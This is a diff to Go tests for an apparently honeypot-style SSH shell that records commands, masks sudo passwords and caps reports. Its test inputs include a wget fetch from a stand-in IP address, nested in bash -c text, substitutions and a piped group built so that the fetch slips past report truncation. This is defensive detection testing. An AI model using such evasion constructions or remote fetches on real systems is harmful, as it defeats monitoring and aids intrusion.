@@ -85,13 +85,13 @@ func TestShellScriptLinesAreReported(t *testing.T) {
 		}
 	}
 
-	// They are counted in the session's reports.
+	// They are counted in the session's reports: at the 64th it ends.
 	script := "sh <<EOF\n" + strings.Repeat("true\n", 60) + "EOF\n" + strings.Repeat("id\n", 10)
-	_, _, _, events := runSplit(testShellEnv(t, "alice"), script, "")
-	if n := len(onlyCommands(events)); n != shellMaxCommands {
-		t.Errorf("%d commands reported", n)
+	out, _, _, events := runSplit(testShellEnv(t, "alice"), script, "")
+	if n := len(onlyCommands(events)); n != shellMaxCommands || strings.Count(out, "uid=") != shellMaxCommands-61 {
+		t.Errorf("%d commands reported, output %q", n, out)
 	}
-	if last := events[len(events)-1]; last.Event != "session_truncated" || last.Detail["reason"] != "commands" {
+	if last := events[len(events)-1]; last.Event != "session_truncated" || last.Detail["reason"] != "reports" {
 		t.Errorf("the last event: %s %+v", last.Event, last.Detail)
 	}
 
@@ -110,8 +110,9 @@ func TestShellScriptLinesAreReported(t *testing.T) {
 	}
 }
 
-// Twelve passwords a script delivers: none of them is left in the line
-// that started the shell, past the ninth included.
+// Twelve passwords a script delivers: none of them is left in the text of
+// the line that started the shell, past the ninth included; each is in
+// that line's password field, and in its own line's.
 func TestShellScriptPasswordsAreAllMasked(t *testing.T) {
 	shortDelays(t, 0, 0, 30*time.Second)
 	var body []string
@@ -122,13 +123,21 @@ func TestShellScriptPasswordsAreAllMasked(t *testing.T) {
 	reported := 0
 	for _, e := range events {
 		for k, v := range e.Detail {
-			if e.Event == "sudo_password" && k == "password" {
-				reported++
+			if k == "password" {
+				if e.Event == "sudo_password" {
+					reported++
+				}
 				continue
 			}
 			if strings.Contains(fmt.Sprint(v), "Sc12-") {
 				t.Errorf("a password in %s.%s: %v", e.Event, k, v)
 			}
+		}
+	}
+	first := onlyCommands(events)[0].Detail["password"]
+	for i := 1; i <= 12; i++ {
+		if !slices.Contains(strings.Split(fmt.Sprint(first), "\n"), fmt.Sprintf("Sc12-%02d", i)) {
+			t.Errorf("Sc12-%02d is not in the password field of %q", i, onlyCommands(events)[0].Detail["command"])
 		}
 	}
 	if reported != shellMaxSudoReports {
@@ -188,10 +197,9 @@ func TestShellMaskingStaysInTheDeliveringCommand(t *testing.T) {
 	}
 }
 
-// Twelve passwords piped to sudo over SSH: nine are reported, each in its
-// sudo_password event and nowhere else; the other three are in no event
-// and no log line, and their commands are masked and say the password was
-// not captured.
+// Twelve passwords piped to sudo over SSH: each is masked in its command,
+// whose event holds it in its password field; nine are also reported in
+// sudo_password events. None is anywhere else, nor in a log line.
 func TestShellTwelvePipedPasswordsNeverLeak(t *testing.T) {
 	shortDelays(t, 0, 0, 30*time.Second)
 	logged := &lockedLog{}
@@ -217,26 +225,30 @@ func TestShellTwelvePipedPasswordsNeverLeak(t *testing.T) {
 	_, _ = session.CombinedOutput(strings.Join(script, "\n"))
 	time.Sleep(100 * time.Millisecond)
 	all := triggers.all()
-	notCaptured := 0
 	for i := 1; i <= 12; i++ {
 		pw := fmt.Sprintf("Pw12-%02d", i)
-		inPassword, elsewhere := 0, 0
+		inSudo, inCommand, elsewhere := 0, 0, 0
 		for _, tr := range all {
 			for k, v := range tr.Detail {
-				if n := strings.Count(fmt.Sprint(v), pw); k == "password" && tr.Detail["event"] == "sudo_password" {
-					inPassword += n
-				} else {
+				switch n := strings.Count(fmt.Sprint(v), pw); {
+				case k == "password" && tr.Detail["event"] == "sudo_password":
+					inSudo += n
+				case k == "password" && tr.Detail["event"] == "command":
+					inCommand += n
+					if tr.Detail["masked"] != true || tr.Detail["command"] != "echo ******** | sudo -S -k id" {
+						t.Errorf("%+v", tr.Detail)
+					}
+				default:
 					elsewhere += n
 				}
 			}
 		}
-		if want := 0; i <= shellMaxSudoReports {
+		want := 0
+		if i <= shellMaxSudoReports {
 			want = 1
-			if inPassword != want {
-				t.Errorf("%s: in %d password fields", pw, inPassword)
-			}
-		} else if inPassword != 0 {
-			t.Errorf("%s: past the ninth, in %d password fields", pw, inPassword)
+		}
+		if inSudo != want || inCommand != 1 {
+			t.Errorf("%s: in %d sudo_password events and %d command events", pw, inSudo, inCommand)
 		}
 		if elsewhere != 0 {
 			t.Errorf("%s: in %d other places", pw, elsewhere)
@@ -245,38 +257,34 @@ func TestShellTwelvePipedPasswordsNeverLeak(t *testing.T) {
 			t.Errorf("%s: in the log", pw)
 		}
 	}
-	for _, tr := range all {
-		if tr.Detail["event"] == "command" && tr.Detail["password_not_captured"] == true {
-			notCaptured++
-			if tr.Detail["masked"] != true || tr.Detail["command"] != "echo ******** | sudo -S -k id" {
-				t.Errorf("%+v", tr.Detail)
-			}
-		}
-	}
-	if notCaptured != 12-shellMaxSudoReports {
-		t.Errorf("%d commands say a password was not captured", notCaptured)
-	}
 }
 
 // A password typed at a prompt is on no command line: it masks nothing,
-// the same text later in a command included.
+// not the command that asked for it (the password "sudo", typed at the
+// prompt of "sudo -l"), nor the same text later.
 func TestShellTypedPasswordMasksNothing(t *testing.T) {
 	shortDelays(t, 0, 0, 30*time.Second)
-	env := testShellEnv(t, "alice")
-	env.PTY = true
-	var events []shellEvent
-	runShellIO(env, "", strings.NewReader("sudo -l\rwhoami\r\x03whoami; echo whoami\rexit\r"), io.Discard, func(e shellEvent) { events = append(events, e) })
-	typed := false
-	for _, e := range events {
-		if e.Event == "sudo_password" && e.Detail["password"] == "whoami" {
-			typed = true
+	for _, c := range []struct{ input, pw, want string }{
+		{"sudo -l\rwhoami\r\x03whoami; echo whoami\rexit\r", "whoami", "sudo -l|whoami|echo whoami|exit"},
+		{"sudo -l\rsudo\r\x03echo sudo\rexit\r", "sudo", "sudo -l|echo sudo|exit"},
+		{"su -\r-\recho -\rexit\r", "-", "su -|echo -|exit"},
+	} {
+		env := testShellEnv(t, "alice")
+		env.PTY = true
+		var events []shellEvent
+		runShellIO(env, "", strings.NewReader(c.input), io.Discard, func(e shellEvent) { events = append(events, e) })
+		typed := false
+		for _, e := range events {
+			if e.Event == "sudo_password" && e.Detail["password"] == c.pw {
+				typed = true
+			}
+			if e.Detail["masked"] != nil || e.Event == "command" && e.Detail["password"] != nil || strings.Contains(fmt.Sprint(e.Detail["command"]), shellMask) {
+				t.Errorf("%q: masked after a typed password: %+v", c.input, e.Detail)
+			}
 		}
-		if e.Detail["masked"] != nil || e.Detail["password_not_captured"] != nil || strings.Contains(fmt.Sprint(e.Detail["command"]), shellMask) {
-			t.Errorf("masked after a typed password: %+v", e.Detail)
+		if got := commandTexts(events); strings.Join(got, "|") != c.want || !typed {
+			t.Errorf("%q: commands %q, the password reported: %v", c.input, got, typed)
 		}
-	}
-	if got := commandTexts(events); strings.Join(got, "|") != "sudo -l|whoami|echo whoami|exit" || !typed {
-		t.Errorf("commands %q, the password reported: %v", got, typed)
 	}
 }
 
@@ -323,51 +331,45 @@ func TestShellTabListIsBounded(t *testing.T) {
 	}
 }
 
-// The commands a child shell runs from -c text, or a substitution from
-// its text, are reported as their own when the report of the command
-// that holds them was cut: what the cut hid is reported. A line is at most
-// shellMaxLine bytes, so the report of its text is cut only when cleaning
-// makes it longer (a byte that is not UTF-8 is reported as U+FFFD, three
-// bytes). A short one is reported once, as its line.
+// Cleaning makes no report longer than its text, so a line (at most
+// shellMaxLine bytes) is never cut: what bash -c's text or a substitution
+// runs is in its line's report. What can still be cut is a command a
+// child shell reads from a script on its standard input, written by the
+// line (a variable's value, a file); and a line's report with its
+// here-documents' bodies. The commands such a cut command runs (a group,
+// bash -c's text, a substitution) are reported as their own, with via.
+// A short one is reported once, as its line.
 func TestShellCutLinesReportWhatTheyRun(t *testing.T) {
 	shortDelays(t, 0, 0, 30*time.Second)
 	junk := strings.Repeat("\xff", 200)
 	wget := "wget http://203.0.113.5/x"
-	for _, c := range []struct{ script, via string }{
-		{"bash -c 'true " + junk + "; " + wget + "'", "bash"},
-		{"sh -c 'true " + junk + "; " + wget + "'", "sh"},
-		{"dash -c 'true " + junk + "; " + wget + "'", "dash"},
-		{"echo $(true " + junk + "; " + wget + ")", "substitution"},
-		{"echo `true " + junk + "; " + wget + "`", "substitution"},
+	for _, script := range []string{
+		"bash -c 'true " + junk + "; " + wget + "'",
+		"sh -c 'true " + junk + "; " + wget + "'",
+		"dash -c 'true " + junk + "; " + wget + "'",
+		"echo $(true " + junk + "; " + wget + ")",
+		"echo `true " + junk + "; " + wget + "`",
 	} {
-		_, _, _, events := runSplit(testShellEnv(t, "alice"), c.script, "")
+		_, _, _, events := runSplit(testShellEnv(t, "alice"), script, "")
 		cmds := onlyCommands(events)
-		got := commandTexts(events)
-		if len(got) != 3 || cmds[0].Detail["truncated"] != true || !strings.HasPrefix(got[1], "true ") || cmds[1].Detail["via"] != c.via ||
-			got[2] != wget || cmds[2].Detail["via"] != c.via || cmds[2].Detail["truncated"] != nil {
-			t.Errorf("%.12q: commands %q, %+v", c.script, got, cmds)
+		if len(cmds) != 1 || !strings.Contains(fmt.Sprint(cmds[0].Detail["command"]), wget) || cmds[0].Detail["truncated"] != nil {
+			t.Errorf("%.12q: %+v", script, cmds)
 		}
 	}
-	// The case as a reviewer wrote it: in an exec request a newline ends
-	// the line, quoted or not, and a line past shellMaxLine bytes is cut
-	// before it runs. The wget is a line of its own, reported as one.
-	comment := "#" + strings.Repeat("x", 519)
-	for _, sh := range []string{"bash", "sh", "dash"} {
-		_, _, _, events := runSplit(testShellEnv(t, "alice"), sh+" -c '"+comment+"\n"+wget+"'", "")
-		if got := commandTexts(events); len(got) != 2 || got[1] != wget+"'" {
-			t.Errorf("%s: %q", sh, got)
-		}
+	// A group a piped script runs, its line longer than a line can be
+	// (echo writes at most one line's worth: three writes make it).
+	a := strings.Repeat("x", 300)
+	_, _, _, events := runSplit(testShellEnv(t, "alice"), "A="+a+"; B=203.0.113.5; { echo -n \"{ true $A\"; echo -n \" $A\"; echo \"; wget http://$B/x; }\"; } | sh", "")
+	cmds := onlyCommands(events)
+	got := commandTexts(events)
+	if len(got) != 6 || cmds[3].Detail["truncated"] != true || cmds[3].Detail["via"] != "sh" || !strings.HasPrefix(got[4], "true x") || cmds[4].Detail["via"] != "sh" ||
+		got[5] != wget || cmds[5].Detail["via"] != "sh" || fmt.Sprint(cmds[5].Detail["targets"]) != "[http://203.0.113.5/x]" {
+		t.Errorf("a long group: %q, %+v", got, cmds)
 	}
 	// Not cut: one report each, as typed.
-	_, _, _, events := runSplit(testShellEnv(t, "alice"), "bash -c 'id; uname'\necho $(whoami)\nsh <<EOF\nid\nEOF", "")
+	_, _, _, events = runSplit(testShellEnv(t, "alice"), "bash -c 'id; uname'\necho $(whoami)\nsh <<EOF\nid\nEOF", "")
 	want := []string{"bash -c 'id; uname'", "echo $(whoami)", "sh <<EOF?id?EOF", "id"}
 	if got := commandTexts(events); fmt.Sprintf("%q", got) != fmt.Sprintf("%q", want) {
 		t.Errorf("short ones: %q, want %q", got, want)
-	}
-	// Counted in the session's reports.
-	many := strings.Repeat("bash -c 'true "+junk+strings.Repeat("; true", 15)+"'\n", 6)
-	_, _, _, events = runSplit(testShellEnv(t, "alice"), many, "")
-	if n := len(onlyCommands(events)); n != shellMaxCommands {
-		t.Errorf("%d commands reported", n)
 	}
 }
